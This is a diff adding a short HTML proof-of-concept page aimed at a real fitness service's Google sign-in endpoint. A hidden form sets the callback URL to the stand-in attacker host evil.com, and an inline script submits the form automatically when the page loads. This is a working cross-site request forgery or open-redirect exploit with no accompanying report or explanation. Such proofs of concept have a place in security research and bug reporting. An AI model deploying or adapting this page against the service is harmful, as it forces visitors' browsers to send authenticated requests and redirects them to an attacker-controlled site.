@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html>
+  <body>
+    <form action="https://www.myfitnesspal.com/api/auth/signin/google-account-create" method="POST">
+      <input type="hidden" name="callbackUrl" value="https://evil.com">
+      <input type="hidden" name="json" value="true">
+      <input type="submit" value="Click Me">
+    </form>
+    <script>
+      document.forms[0].submit();
+    </script>
+  </body>
+</html>
